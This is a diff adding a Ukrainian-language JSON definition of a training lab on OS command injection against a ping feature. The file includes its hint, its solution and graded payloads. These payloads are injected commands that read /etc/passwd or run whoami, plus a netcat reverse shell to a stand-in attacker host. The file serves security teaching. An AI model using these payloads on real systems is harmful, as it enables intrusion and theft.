@@ -1,0 +1,55 @@
+{
+  "id": "command-injection",
+  "title": "OS Command Injection: Виконання системних команд",
+  "description": "Використайте вразливість ін'єкції команд для виконання довільних системних команд",
+  "difficulty": "Середній",
+  "category": "Command Injection",
+  "task": "Додаток дозволяє перевіряти доступність серверів через ping. Знайдіть вразливість command injection та використайте її для читання файлів системи.",
+  "goal": "Прочитати вміст файлу /etc/passwd (або аналогічного тестового файлу)",
+  "hint": "Використовуйте символи розділення команд: ; & | && ||. Спробуйте: ; cat /etc/passwd або && ls -la",
+  "solution_approach": "127.0.0.1; cat /etc/passwd або 127.0.0.1 && whoami",
+  "validation": {
+    "type": "command_execution",
+    "check": "file_content_displayed",
+    "expected_file": "/etc/passwd"
+  },
+  "vulnerable_function": "ping -c 4 ${user_input}",
+  "command_separators": [
+    "; - виконує наступну команду незалежно від результату першої",
+    "& - виконує команду у фоні",
+    "| - передає вивід першої команди як вхід другої",
+    "&& - виконує наступну команду тільки якщо перша успішна",
+    "|| - виконує наступну команду тільки якщо перша провалилася"
+  ],
+  "exploitation_examples": [
+    {
+      "input": "127.0.0.1; whoami",
+      "result": "Відображає поточного користувача"
+    },
+    {
+      "input": "127.0.0.1 && cat /etc/passwd",
+      "result": "Читає файл з користувачами системи"
+    },
+    {
+      "input": "127.0.0.1; ls -la",
+      "result": "Показує список файлів у директорії"
+    }
+  ],
+  "challenges": [
+    {
+      "level": "Базовий",
+      "task": "Виконати whoami",
+      "payload": "; whoami"
+    },
+    {
+      "level": "Середній",
+      "task": "Прочитати файл",
+      "payload": "; cat /etc/passwd"
+    },
+    {
+      "level": "Складний",
+      "task": "Reverse shell (симуляція)",
+      "payload": "; nc attacker.com 4444 -e /bin/bash"
+    }
+  ]
+}
